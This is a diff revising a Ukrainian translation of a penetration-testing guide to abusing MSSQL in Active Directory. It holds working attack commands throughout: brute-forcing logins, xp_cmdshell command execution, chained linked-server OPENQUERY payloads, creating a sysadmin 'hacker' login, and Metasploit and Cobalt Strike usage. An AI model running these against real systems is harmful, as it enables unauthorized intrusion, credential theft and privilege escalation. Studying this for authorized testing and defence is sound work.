@@ -1,15 +1,16 @@
-# Зловживання MSSQL в AD
+# <span class="translation-source-anchor" id="mssql-ad-abuse"></span>Зловживання MSSQL в AD
 
 {{#include ../../banners/hacktricks-training.md}}
 
 
-## **Перерахування / виявлення MSSQL**
+## <span class="translation-source-anchor" id="mssql-enumeration--discovery"></span>**Перерахування / виявлення MSSQL**
 
 ### Python
 
-Інструмент [MSSQLPwner](https://github.com/ScorpionesLabs/MSSqlPwner) базується на Impacket. Він підтримує автентифікацію за допомогою квитків Kerberos та атаки через ланцюжки пов’язаних серверів.<sup>[[1]](#references)</sup>
+Інструмент [MSSQLPwner](https://github.com/ScorpionesLabs/MSSqlPwner) базується на Impacket. Він підтримує автентифікацію за допомогою квитків Kerberos і атаки через ланцюжки пов’язаних серверів.<sup>[[1]](#references)</sup>
 
 <figure><img src="https://raw.githubusercontent.com/ScorpionesLabs/MSSqlPwner/main/assets/interractive.png"></figure>
+  
 ```shell
 # Interactive mode
 mssqlpwner corp.com/user:lab@192.168.1.65 -windows-auth interactive
@@ -79,7 +80,9 @@ mssqlpwner hosts.txt brute -ul users.txt -pl passwords.txt
 mssqlpwner hosts.txt brute -ul users.txt -hl hashes.txt
 
 ```
-### Перерахування з мережі без доменної сесії
+
+### <span class="translation-source-anchor" id="enumerating-from-the-network-without-domain-session"></span>Перерахування через мережу без доменного сеансу
+
 ```
 
 # Interactive mode
@@ -87,14 +90,18 @@ mssqlpwner hosts.txt brute -ul users.txt -hl hashes.txt
 mssqlpwner corp.com/user:lab@192.168.1.65 -windows-auth interactive
 
 ```
+
 ---
 ### PowerShell
 
-Модуль PowerShell [PowerUpSQL](https://github.com/NetSPI/PowerUpSQL) надає функції для виявлення, аудиту та експлуатації середовищ SQL Server.<sup>[[2]](#references)</sup>
+Модуль PowerShell [PowerUpSQL](https://github.com/NetSPI/PowerUpSQL) надає функції виявлення, аудиту та експлуатації вразливостей у середовищах SQL Server.<sup>[[2]](#references)</sup>
+
 ```bash
 Import-Module .\PowerupSQL.psd1
 ```
-### Перерахування з мережі без доменної сесії
+
+### <span class="translation-source-anchor" id="enumerating-from-the-network-without-domain-session-1"></span>Перерахування через мережу без доменного сеансу
+
 ```bash
 # Get local MSSQL instance (if any)
 Get-SQLInstanceLocal
@@ -108,7 +115,9 @@ Get-Content c:\temp\computers.txt | Get-SQLInstanceScanUDP –Verbose –Threads
 #The discovered MSSQL servers must be on the file: C:\temp\instances.txt
 Get-SQLInstanceFile -FilePath C:\temp\instances.txt | Get-SQLConnectionTest -Verbose -Username test -Password test
 ```
-### Перерахування зсередини домену
+
+### <span class="translation-source-anchor" id="enumerating-from-inside-the-domain"></span>Перелік зсередини домену
+
 ```bash
 # Get local MSSQL instance (if any)
 Get-SQLInstanceLocal
@@ -122,7 +131,7 @@ Get-SQLInstanceDomain | Get-SQLServerinfo -Verbose
 Invoke-SQLAuditWeakLoginPw
 
 # Search SPNs of common software and try the default creds
-Get-SQLServerDefaultLoginPw
+Get-SQLServerDefaultLoginPw 
 
 #Test connections with each one
 Get-SQLInstanceDomain | Get-SQLConnectionTestThreaded -verbose
@@ -133,9 +142,11 @@ Get-SQLInstanceDomain | Get-SQLServerInfo -Verbose
 # Get DBs, test connections and get info in one line
 Get-SQLInstanceDomain | Get-SQLConnectionTest | ? { $_.Status -eq "Accessible" } | Get-SQLServerInfo
 ```
-## Базове зловживання MSSQL
 
-### Доступ до БД
+## <span class="translation-source-anchor" id="mssql-basic-abuse"></span>Основні способи зловживання MSSQL
+
+### <span class="translation-source-anchor" id="access-db"></span>Доступ до БД
+
 ```bash
 # List databases
 Get-SQLInstanceDomain | Get-SQLDatabase
@@ -159,29 +170,33 @@ Invoke-SQLDumpInfo -Verbose -Instance "dcorp-mssql"
 ## This won't use trusted SQL links
 Get-SQLInstanceDomain | Get-SQLConnectionTest | ? { $_.Status -eq "Accessible" } | Get-SQLColumnSampleDataThreaded -Keywords "password" -SampleSize 5 | select instance, database, column, sample | ft -autosize
 ```
+
 ### MSSQL RCE
 
 Також може бути можливо **виконувати команди** на хості MSSQL через `xp_cmdshell`.<sup>[[5]](#references)</sup>
+
 ```bash
 Invoke-SQLOSCmd -Instance "srv.sub.domain.local,1433" -Command "whoami" -RawResults
 # Invoke-SQLOSCmd automatically checks if xp_cmdshell is enable and enables it if necessary
 ```
-Перевірте сторінку, згадану в **наступному розділі, щоб дізнатися, як зробити це вручну.**
 
-### MSSQL Basic Hacking Tricks
+Перегляньте сторінку, згадану в **наступному розділі, щоб дізнатися, як зробити це вручну.**
+
+### <span class="translation-source-anchor" id="mssql-basic-hacking-tricks"></span>Базові прийоми зламу MSSQL
 
 
 {{#ref}}
 ../../network-services-pentesting/pentesting-mssql-microsoft-sql-server/
 {{#endref}}
 
-## Надійні зв’язки MSSQL
+## <span class="translation-source-anchor" id="mssql-trusted-links"></span>Довірені зв’язки MSSQL
 
-Якщо один екземпляр MSSQL довіряє іншому через конфігурацію linked-server, користувач із достатніми дозволами може **використати цей зв’язок довіри для виконання запитів на іншому екземплярі**. Такі зв’язки можна об’єднувати в ланцюжки, потенційно досягнувши неправильно налаштованого сервера, на якому користувач може виконувати команди.<sup>[[3]](#references)</sup>
+Якщо один екземпляр MSSQL довіряє іншому через конфігурацію пов’язаного сервера, користувач із достатніми правами може **скористатися цими довірчими відносинами, щоб виконувати запити на іншому екземплярі**. Такі зв’язки можна об’єднувати в ланцюжок і потенційно дістатися до неправильно налаштованого сервера, на якому користувач може виконувати команди.<sup>[[3]](#references)</sup>
 
-**Зв’язки між базами даних працюють навіть через forest trusts.**
+**Зв’язки між базами даних працюють навіть за наявності довірчих відносин між лісами.**
 
-### Зловживання Powershell
+### <span class="translation-source-anchor" id="powershell-abuse"></span>Зловживання Powershell
+
 ```bash
 #Look for MSSQL links from an accessible instance
 Get-SQLServerLink -Instance dcorp-mssql -Verbose #Check for DatabaseLinkId > 0
@@ -213,51 +228,61 @@ Get-SQLQuery -Instance "sql.domain.io,1433" -Query 'EXEC(''sp_configure ''''xp_c
 ## If you see the results of @@selectname, it worked
 Get-SQLQuery -Instance "sql.rto.local,1433" -Query 'SELECT * FROM OPENQUERY("sql.rto.external", ''select @@servername; exec xp_cmdshell ''''powershell whoami'''''');'
 ```
-Ще одним інструментом, який можна використати, є [**SharpSQLPwn**](https://github.com/lefayjey/SharpSQLPwn):<sup>[[6]](#references)</sup>
+
+Ще один інструмент, який можна використати, — [**SharpSQLPwn**](https://github.com/lefayjey/SharpSQLPwn):<sup>[[6]](#references)</sup>
+
 ```bash
 SharpSQLPwn.exe /modules:LIC /linkedsql:<fqdn of SQL to exeecute cmd in> /cmd:whoami /impuser:sa
 # Cobalt Strike
 inject-assembly 4704 ../SharpCollection/SharpSQLPwn.exe /modules:LIC /linkedsql:<fqdn of SQL to exeecute cmd in> /cmd:whoami /impuser:sa
 ```
+
 ### Metasploit
 
-За допомогою Metasploit можна легко перевірити довірені зв’язки.
+Ви можете легко перевірити наявність довірених зв’язків за допомогою Metasploit.
+
 ```bash
 #Set username, password, windows auth (if using AD), IP...
 msf> use exploit/windows/mssql/mssql_linkcrawler
 [msf> set DEPLOY true] #Set DEPLOY to true if you want to abuse the privileges to obtain a meterpreter session
 ```
-Metasploit намагається зловживати лише функцією `OPENQUERY()`. Якщо виконання команд через `OPENQUERY()` не вдається, спробуйте **метод `EXECUTE` вручну**, як описано нижче.<sup>[[4]](#references)</sup>
 
-### Вручну - Openquery()
+Metasploit намагається зловживати лише функцією `OPENQUERY()`. Якщо виконати команди через `OPENQUERY()` не вдається, спробуйте метод `EXECUTE` **вручну**, як описано нижче.<sup>[[4]](#references)</sup>
 
-З **Linux** можна отримати консольну оболонку MSSQL за допомогою **sqsh** і **mssqlclient.py.**
+### <span class="translation-source-anchor" id="manual---openquery"></span>Вручну — Openquery()
 
-У **Windows** також можна знайти зв'язки та виконувати команди вручну за допомогою **MSSQL-клієнта, такого як** [**HeidiSQL**](https://www.heidisql.com).<sup>[[7]](#references)</sup>
+У **Linux** можна отримати консольну оболонку MSSQL за допомогою **sqsh** і **mssqlclient.py.**
 
-_Увійдіть за допомогою Windows authentication:_
+У **Windows** також можна знайти зв’язки та виконувати команди вручну за допомогою **клієнта MSSQL, такого як** [**HeidiSQL**](https://www.heidisql.com).<sup>[[7]](#references)</sup>
 
-![Metasploit - Вручну - Openquery(): Вхід за допомогою Windows authentication](<../../images/image (808).png>)
+_Увійдіть за допомогою автентифікації Windows:_
 
-#### Пошук надійних зв'язків
+![Metasploit — вручну — Openquery(): вхід за допомогою автентифікації Windows](<../../images/image (808).png>)
+
+#### <span class="translation-source-anchor" id="find-trustable-links"></span>Знайдіть довірені зв’язки
+
 ```sql
 select * from master..sysservers;
 EXEC sp_linkedservers;
 ```
-![Manual - Openquery() - Пошук довірених посилань: EXEC sp linkedservers;](<../../images/image (716).png>)
 
-#### Виконання запитів через довірене посилання
+![Посібник — Openquery() — пошук довірених зв’язків: EXEC sp linkedservers;](<../../images/image (716).png>)
 
-Виконуйте запити через посилання (наприклад, знаходьте більше посилань у новому доступному екземплярі):
+#### <span class="translation-source-anchor" id="execute-queries-in-trustable-link"></span>Виконання запитів через довірений зв’язок
+
+Виконуйте запити через зв’язок (наприклад, щоб знайти додаткові зв’язки в новому доступному екземплярі):
+
 ```sql
 select * from openquery("dcorp-sql1", 'select * from master..sysservers')
 ```
+
 > [!WARNING]
-> Перевіряйте, де використовуються подвійні та одинарні лапки — важливо використовувати їх саме так.
+> Перевірте, де використовуються подвійні, а де одинарні лапки: важливо використовувати їх саме так.
 
-![Find Trustable Links - Execute queries in trustable link: Check where double and single quotes are used, it's important to use them that way](<../../images/image (643).png>)
+![Пошук довірених зв’язків — виконання запитів через довірений зв’язок: перевірте, де використовуються подвійні, а де одинарні лапки; важливо використовувати їх саме так](<../../images/image (643).png>)
 
-Ви можете продовжити вручну проходити ці ланцюжки довірених посилань.
+Ви можете продовжити вручну переходити цими ланцюжками довірених зв’язків.
+
 ```sql
 # First level RCE
 SELECT * FROM OPENQUERY("<computer>", 'select @@servername; exec xp_cmdshell ''powershell -w hidden -enc blah''')
@@ -265,28 +290,31 @@ SELECT * FROM OPENQUERY("<computer>", 'select @@servername; exec xp_cmdshell ''p
 # Second level RCE
 SELECT * FROM OPENQUERY("<computer1>", 'select * from openquery("<computer2>", ''select @@servername; exec xp_cmdshell ''''powershell -enc blah'''''')')
 ```
-Якщо ви не можете виконувати такі дії, як `exec xp_cmdshell`, через `OPENQUERY()`, спробуйте метод `EXECUTE`.
 
-### Вручну - EXECUTE
+Якщо вам не вдається виконати дії, як-от `exec xp_cmdshell`, через `OPENQUERY()`, спробуйте метод `EXECUTE`.
 
-Ви також можете зловживати trusted links за допомогою `EXECUTE`:
+### <span class="translation-source-anchor" id="manual---execute"></span>Вручну — EXECUTE
+
+Ви також можете зловживати довіреними зв’язками за допомогою `EXECUTE`:
+
 ```bash
 #Create user and give admin privileges
 EXECUTE('EXECUTE(''CREATE LOGIN hacker WITH PASSWORD = ''''P@ssword123.'''' '') AT "DOMINIO\SERVER1"') AT "DOMINIO\SERVER2"
 EXECUTE('EXECUTE(''sp_addsrvrolemember ''''hacker'''' , ''''sysadmin'''' '') AT "DOMINIO\SERVER1"') AT "DOMINIO\SERVER2"
 ```
-## Локальне підвищення привілеїв
 
-Обліковий запис служби **MSSQL** часто має право користувача **`SeImpersonatePrivilege`**, яке дозволяє обліковому запису видавати себе за клієнта після автентифікації.
+## <span class="translation-source-anchor" id="local-privilege-escalation"></span>Локальне підвищення привілеїв
 
-Стратегія, яку розробили багато авторів, полягає в тому, щоб змусити службу SYSTEM автентифікуватися до rogue- або man-in-the-middle-служби, створеної атакувальником. Після цього rogue-служба може видати себе за службу SYSTEM, поки та намагається автентифікуватися.
+**Обліковий запис служби MSSQL** часто має право користувача **`SeImpersonatePrivilege`**, яке дає змогу цьому обліковому запису видавати себе за клієнта після автентифікації.
 
-[SweetPotato](https://github.com/CCob/SweetPotato) об'єднує кілька таких технік і може виконуватися через команду Beacon `execute-assembly`.<sup>[[8]](#references)</sup>
+Стратегія, яку запропонували багато авторів, полягає в тому, щоб змусити службу SYSTEM автентифікуватися в підставній службі або службі-посереднику, створеній зловмисником. Після цього підставна служба може видавати себе за службу SYSTEM, поки та намагається автентифікуватися.
+
+[SweetPotato](https://github.com/CCob/SweetPotato) об’єднує кілька таких методів, і його можна запустити за допомогою команди Beacon `execute-assembly`.<sup>[[8]](#references)</sup>
 
 
 
-### NTLM Relay до SCCM Management Point (вилучення секретів OSD)
-Дізнайтеся, як стандартні SQL-ролі **Management Points** SCCM можна використати для вилучення Network Access Account і секретів Task-Sequence безпосередньо з бази даних сайту:
+### <span class="translation-source-anchor" id="sccm-management-point-ntlm-relay-osd-secret-extraction"></span>NTLM-ретрансляція через точку керування SCCM (витягування секретів OSD)
+Дізнайтеся, як можна використати стандартні ролі SQL **точок керування** SCCM, щоб отримати секрети облікового запису доступу до мережі та послідовності завдань безпосередньо з бази даних сайту:
 
 {{#ref}}
 sccm-management-point-relay-sql-policy-secrets.md
@@ -296,7 +324,7 @@ sccm-management-point-relay-sql-policy-secrets.md
 
 - [1] [ScorpionesLabs – MSSqlPwner](https://github.com/ScorpionesLabs/MSSqlPwner)
 - [2] [NetSPI – PowerUpSQL](https://github.com/NetSPI/PowerUpSQL)
-- [3] [Microsoft Learn – Пов'язані сервери (Database Engine)](https://learn.microsoft.com/en-us/sql/relational-databases/linked-servers/linked-servers-database-engine?view=sql-server-ver17)
+- [3] [Microsoft Learn – Зв’язані сервери (рушій бази даних)](https://learn.microsoft.com/en-us/sql/relational-databases/linked-servers/linked-servers-database-engine?view=sql-server-ver17)
 - [4] [Microsoft Learn – OPENQUERY](https://learn.microsoft.com/en-us/sql/t-sql/functions/openquery-transact-sql?view=sql-server-ver17)
 - [5] [Microsoft Learn – Параметр конфігурації сервера xp_cmdshell](https://learn.microsoft.com/en-us/sql/database-engine/configure-windows/xp-cmdshell-server-configuration-option?view=sql-server-ver17)
 - [6] [lefayjey – SharpSQLPwn](https://github.com/lefayjey/SharpSQLPwn)
